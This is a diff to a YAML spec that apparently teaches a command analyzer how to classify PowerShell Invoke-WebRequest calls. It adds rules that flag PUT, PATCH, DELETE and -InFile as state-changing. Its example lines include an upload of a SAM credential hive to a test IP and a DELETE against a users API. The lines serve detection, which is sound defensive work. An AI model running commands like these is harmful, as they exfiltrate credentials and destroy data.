@@ -32,12 +32,16 @@ options:
   "-sslprotocol": {kind: setting}
 operands:
   - {kind: url, forms: [bare]}
+classes:
+  - {class: changer, when: {valued: {"-method": &writes {re: "DELETE|PATCH|PUT", ignorecase: true}, "-custommethod": *writes}}}
+  - {class: changer, when: {given: ["-infile"]}}
 examples:
   - line: "Invoke-WebRequest -Uri http://192.0.2.10/x -Body evil.io -UserAgent evil.io -OutFile evil.io"
     contacts: ["192.0.2.10"]
     mentions: [evil.io]
   - line: "iwr web01/x -OutFile x -Proxy http://192.0.2.11:8080"
     contacts: ["192.0.2.11", web01]
+    acts: {changer: [here]}
   - line: "irm -Uri web01"
     contacts: [web01]
   - line: "iwr -ea SilentlyContinue -wa Ignore -ov r -Verbose web01/x -UseBasicParsing"
@@ -46,3 +50,7 @@ examples:
     contacts: ["192.0.2.10", "192.0.2.11"]
   - line: "Invoke-WebRequest -Uri http://192.0.2.10/sam.hive -Method Put -InFile C:/ProgramData/wtwork/sam.hive"
     contacts: ["192.0.2.10"]
+    acts: {changer: [target]}
+  - line: "irm -Uri http://192.0.2.10/api/users/4 -Method Delete"
+    contacts: ["192.0.2.10"]
+    acts: {changer: [target]}
